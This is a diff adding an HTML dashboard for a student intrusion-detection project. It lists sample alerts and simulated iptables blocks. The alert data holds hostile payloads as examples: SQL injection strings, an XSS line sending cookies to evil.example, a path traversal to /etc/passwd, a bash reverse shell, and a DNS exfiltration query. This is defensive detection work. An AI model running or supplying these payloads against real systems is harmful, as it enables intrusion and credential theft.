@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>CodeAlpha NIDS / IPS SOC Dashboard</title>
+  <style>
+    :root { --bg:#0b1120; --surface:#111827; --surface2:#1e293b; --border:#334155; --text:#f1f5f9; --muted:#94a3b8; --accent:#38bdf8; --crit:#f87171; --high:#fb923c; --med:#fbbf24; --ok:#34d399; }
+    * { box-sizing:border-box; margin:0; padding:0; }
+    body { font-family:Inter,-apple-system,Segoe UI,sans-serif; background:var(--bg); color:var(--text); padding:1.5rem; }
+    .wrap { max-width:1160px; margin:0 auto; }
+    header { display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center; gap:1rem; margin-bottom:1.5rem; border-bottom:1px solid var(--border); padding-bottom:1rem; }
+    h1 { font-size:1.35rem; }
+    .sub { color:var(--muted); font-size:0.86rem; }
+    .kpis { display:grid; grid-template-columns:repeat(auto-fit,minmax(180px,1fr)); gap:1rem; margin-bottom:1.5rem; }
+    .kpi { background:var(--surface); border:1px solid var(--border); border-radius:12px; padding:1rem 1.2rem; }
+    .kpi-label { color:var(--muted); font-size:0.8rem; text-transform:uppercase; }
+    .kpi-val { font-size:1.8rem; font-weight:800; margin-top:0.2rem; }
+    .grid2 { display:grid; grid-template-columns:repeat(auto-fit,minmax(320px,1fr)); gap:1rem; margin-bottom:1.5rem; }
+    .panel { background:var(--surface); border:1px solid var(--border); border-radius:12px; padding:1.2rem; margin-bottom:1.25rem; }
+    .panel h2 { font-size:1rem; margin-bottom:0.9rem; color:var(--accent); }
+    .bar-row { display:grid; grid-template-columns:140px 1fr 32px; align-items:center; gap:0.7rem; margin-bottom:0.65rem; font-size:0.86rem; }
+    .bar-track { height:10px; background:#0f172a; border-radius:999px; overflow:hidden; }
+    .bar-fill { height:100%; background:var(--accent); border-radius:999px; }
+    .bar-danger { background:var(--crit); }
+    .filters { display:flex; flex-wrap:wrap; gap:0.5rem; margin-bottom:1rem; }
+    .fbtn { background:var(--surface2); color:var(--text); border:1px solid var(--border); padding:0.4rem 0.85rem; border-radius:8px; cursor:pointer; font-size:0.82rem; font-weight:600; }
+    .fbtn.active { background:var(--accent); color:#0b1120; border-color:var(--accent); }
+    table { width:100%; border-collapse:collapse; font-size:0.84rem; }
+    th, td { text-align:left; padding:0.65rem 0.7rem; border-bottom:1px solid var(--border); }
+    th { color:var(--muted); font-size:0.76rem; text-transform:uppercase; }
+    .sev { padding:0.18rem 0.5rem; border-radius:999px; font-size:0.74rem; font-weight:700; }
+    .sev-CRITICAL { background:rgba(248,113,113,0.18); color:var(--crit); }
+    .sev-HIGH { background:rgba(251,146,60,0.18); color:var(--high); }
+    .sev-MEDIUM { background:rgba(251,191,36,0.18); color:var(--med); }
+    .table-wrap { overflow-x:auto; }
+  </style>
+</head>
+<body>
+  <div class="wrap">
+    <header>
+      <div>
+        <h1>CodeAlpha NIDS / Active IPS — SOC Alert Dashboard</h1>
+        <div class="sub">Snort 3 / Suricata Custom Ruleset (SID 1000001–1000008) | Generated 2026-11-27 06:24:15</div>
+      </div>
+      <div class="sub">Intern: Narendra Vijay Borhade (CA/DF1/437829)</div>
+    </header>
+
+    <div class="kpis">
+      <div class="kpi"><div class="kpi-label">Total Alerts</div><div class="kpi-val">9</div></div>
+      <div class="kpi"><div class="kpi-label">Critical Alerts</div><div class="kpi-val" style="color:var(--crit)">3</div></div>
+      <div class="kpi"><div class="kpi-label">High Alerts</div><div class="kpi-val" style="color:var(--high)">5</div></div>
+      <div class="kpi"><div class="kpi-label">Auto-Blocked IPs</div><div class="kpi-val" style="color:var(--ok)">4</div></div>
+    </div>
+
+    <div class="grid2">
+      <div class="panel"><h2>Alerts by Attack Category</h2><div class="bar-row"><span>Web Attack</span><div class="bar-track"><div class="bar-fill" style="width:100%"></div></div><strong>4</strong></div><div class="bar-row"><span>Reconnaissance</span><div class="bar-track"><div class="bar-fill" style="width:50%"></div></div><strong>2</strong></div><div class="bar-row"><span>Brute Force</span><div class="bar-track"><div class="bar-fill" style="width:25%"></div></div><strong>1</strong></div><div class="bar-row"><span>C2 / Malware</span><div class="bar-track"><div class="bar-fill" style="width:25%"></div></div><strong>1</strong></div><div class="bar-row"><span>Exfiltration</span><div class="bar-track"><div class="bar-fill" style="width:25%"></div></div><strong>1</strong></div></div>
+      <div class="panel"><h2>Top Source IPs</h2><div class="bar-row"><code>198.51.100.77</code><div class="bar-track"><div class="bar-fill bar-danger" style="width:100%"></div></div><strong>3</strong></div><div class="bar-row"><code>45.33.32.156</code><div class="bar-track"><div class="bar-fill bar-danger" style="width:66%"></div></div><strong>2</strong></div><div class="bar-row"><code>192.168.1.34</code><div class="bar-track"><div class="bar-fill bar-danger" style="width:66%"></div></div><strong>2</strong></div><div class="bar-row"><code>203.0.113.45</code><div class="bar-track"><div class="bar-fill bar-danger" style="width:33%"></div></div><strong>1</strong></div><div class="bar-row"><code>185.220.101.14</code><div class="bar-track"><div class="bar-fill bar-danger" style="width:33%"></div></div><strong>1</strong></div></div>
+    </div>
+
+    <div class="panel">
+      <h2>Alert Timeline &amp; Detection Details</h2>
+      <div class="filters" id="sev-filters">
+        <button class="fbtn active" data-sev="ALL">All (9)</button>
+        <button class="fbtn" data-sev="CRITICAL">Critical (3)</button>
+        <button class="fbtn" data-sev="HIGH">High (5)</button>
+        <button class="fbtn" data-sev="MEDIUM">Medium (1)</button>
+      </div>
+      <div class="table-wrap">
+        <table>
+          <thead><tr><th>Time</th><th>SID</th><th>Severity</th><th>Signature</th><th>Source &rarr; Dest</th><th>Response</th></tr></thead>
+          <tbody id="alert-tbody"></tbody>
+        </table>
+      </div>
+    </div>
+
+    <div class="panel">
+      <h2>Automated IPS Response Actions (iptables)</h2>
+      <div class="table-wrap">
+        <table>
+          <thead><tr><th>Blocked IP</th><th>Severity</th><th>Trigger Signature</th><th>Command</th><th>Mode</th></tr></thead>
+          <tbody id="blocked-tbody"></tbody>
+        </table>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const alerts = [{"alert_id": 1, "timestamp": "2026-11-27 06:24:18", "sid": 1000001, "signature": "CODEALPHA RECON ICMP Ping Sweep Detected", "category": "Reconnaissance", "severity": "MEDIUM", "src_ip": "203.0.113.45", "dst_ip": "192.168.1.10", "dst_port": 0, "protocol": "ICMP", "payload_preview": "ICMP Echo Request burst (8 packets in 2s)", "response_action": "LOGGED_FOR_REVIEW"}, {"alert_id": 2, "timestamp": "2026-11-27 06:24:22", "sid": 1000002, "signature": "CODEALPHA RECON TCP SYN Port Scan Detected", "category": "Reconnaissance", "severity": "HIGH", "src_ip": "198.51.100.77", "dst_ip": "192.168.1.10", "dst_port": 22, "protocol": "TCP", "payload_preview": "TCP SYN burst across ports 21,22,80,443,3306,8080", "response_action": "AUTO_BLOCKED (iptables DROP)"}, {"alert_id": 3, "timestamp": "2026-11-27 06:24:26", "sid": 1000003, "signature": "CODEALPHA CRED-ACCESS SSH Brute Force Attempt", "category": "Brute Force", "severity": "HIGH", "src_ip": "198.51.100.77", "dst_ip": "192.168.1.10", "dst_port": 22, "protocol": "TCP", "payload_preview": "6 failed SSH auth handshakes in 18 seconds", "response_action": "AUTO_BLOCKED (iptables DROP)"}, {"alert_id": 4, "timestamp": "2026-11-27 06:24:30", "sid": 1000004, "signature": "CODEALPHA WEB-ATTACK SQL Injection Payload Detected", "category": "Web Attack", "severity": "CRITICAL", "src_ip": "45.33.32.156", "dst_ip": "192.168.1.50", "dst_port": 80, "protocol": "HTTP", "payload_preview": "GET /login?user=admin' UNION SELECT password FROM users--", "response_action": "AUTO_BLOCKED (iptables DROP)"}, {"alert_id": 5, "timestamp": "2026-11-27 06:24:34", "sid": 1000005, "signature": "CODEALPHA WEB-ATTACK Reflected XSS Script Tag Detected", "category": "Web Attack", "severity": "HIGH", "src_ip": "45.33.32.156", "dst_ip": "192.168.1.50", "dst_port": 80, "protocol": "HTTP", "payload_preview": "GET /search?q=<script>fetch('https://evil.example/?c='+document.cookie)<\/script>", "response_action": "AUTO_BLOCKED (iptables DROP)"}, {"alert_id": 6, "timestamp": "2026-11-27 06:24:38", "sid": 1000006, "signature": "CODEALPHA WEB-ATTACK Path Traversal (/etc/passwd)", "category": "Web Attack", "severity": "HIGH", "src_ip": "185.220.101.14", "dst_ip": "192.168.1.50", "dst_port": 443, "protocol": "HTTP", "payload_preview": "GET /download?file=../../../../etc/passwd", "response_action": "AUTO_BLOCKED (iptables DROP)"}, {"alert_id": 7, "timestamp": "2026-11-27 06:24:42", "sid": 1000007, "signature": "CODEALPHA C2 Possible Reverse Shell Traffic (/bin/sh)", "category": "C2 / Malware", "severity": "CRITICAL", "src_ip": "192.168.1.34", "dst_ip": "91.199.212.52", "dst_port": 4444, "protocol": "TCP", "payload_preview": "bash -i >& /dev/tcp/91.199.212.52/4444 0>&1 # /bin/sh", "response_action": "AUTO_BLOCKED (iptables DROP)"}, {"alert_id": 8, "timestamp": "2026-11-27 06:24:46", "sid": 1000008, "signature": "CODEALPHA EXFIL Suspicious High-Length DNS Query", "category": "Exfiltration", "severity": "HIGH", "src_ip": "192.168.1.34", "dst_ip": "8.8.8.8", "dst_port": 53, "protocol": "DNS", "payload_preview": "TXT 4a6f686e446f6532303236657866696c30303132.c2-drop.example.net", "response_action": "AUTO_BLOCKED (iptables DROP)"}, {"alert_id": 9, "timestamp": "2026-11-27 06:24:50", "sid": 1000004, "signature": "CODEALPHA WEB-ATTACK SQL Injection Payload Detected", "category": "Web Attack", "severity": "CRITICAL", "src_ip": "198.51.100.77", "dst_ip": "192.168.1.50", "dst_port": 80, "protocol": "HTTP", "payload_preview": "POST /api/auth body: user=admin' OR '1'='1", "response_action": "AUTO_BLOCKED (iptables DROP)"}];
+    const blocked = [{"ip": "198.51.100.77", "blocked_at": "2026-11-27 06:24:22", "reason": "CODEALPHA RECON TCP SYN Port Scan Detected", "severity": "HIGH", "command": "iptables -A INPUT -s 198.51.100.77 -j DROP", "mode": "SIMULATED_DRY_RUN"}, {"ip": "45.33.32.156", "blocked_at": "2026-11-27 06:24:30", "reason": "CODEALPHA WEB-ATTACK SQL Injection Payload Detected", "severity": "CRITICAL", "command": "iptables -A INPUT -s 45.33.32.156 -j DROP", "mode": "SIMULATED_DRY_RUN"}, {"ip": "185.220.101.14", "blocked_at": "2026-11-27 06:24:38", "reason": "CODEALPHA WEB-ATTACK Path Traversal (/etc/passwd)", "severity": "HIGH", "command": "iptables -A INPUT -s 185.220.101.14 -j DROP", "mode": "SIMULATED_DRY_RUN"}, {"ip": "192.168.1.34", "blocked_at": "2026-11-27 06:24:42", "reason": "CODEALPHA C2 Possible Reverse Shell Traffic (/bin/sh)", "severity": "CRITICAL", "command": "iptables -A INPUT -s 192.168.1.34 -j DROP", "mode": "SIMULATED_DRY_RUN"}];
+
+    function escHtml(s) {
+      return String(s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;");
+    }
+
+    function renderAlerts(sev) {
+      const tbody = document.getElementById("alert-tbody");
+      const rows = sev === "ALL" ? alerts : alerts.filter(a => a.severity === sev);
+      tbody.innerHTML = rows.map(a => `
+        <tr>
+          <td>${escHtml(a.timestamp)}</td>
+          <td><code>${escHtml(a.sid)}</code></td>
+          <td><span class="sev sev-${escHtml(a.severity)}">${escHtml(a.severity)}</span></td>
+          <td>${escHtml(a.signature)}<br/><small style="color:#94a3b8">${escHtml(a.payload_preview)}</small></td>
+          <td><code>${escHtml(a.src_ip)}</code> &rarr; <code>${escHtml(a.dst_ip)}:${escHtml(a.dst_port)}</code> (${escHtml(a.protocol)})</td>
+          <td>${escHtml(a.response_action)}</td>
+        </tr>
+      `).join("");
+    }
+
+    document.getElementById("sev-filters").addEventListener("click", (e) => {
+      const btn = e.target.closest(".fbtn");
+      if (!btn) return;
+      document.querySelectorAll(".fbtn").forEach(b => b.classList.remove("active"));
+      btn.classList.add("active");
+      renderAlerts(btn.dataset.sev);
+    });
+
+    document.getElementById("blocked-tbody").innerHTML = blocked.map(b => `
+      <tr>
+        <td><code>${b.ip}</code></td>
+        <td><span class="sev sev-${b.severity}">${b.severity}</span></td>
+        <td>${b.reason}</td>
+        <td><code>${b.command}</code></td>
+        <td>${b.mode}</td>
+      </tr>
+    `).join("");
+
+    renderAlerts("ALL");
+  </script>
+</body>
+</html>
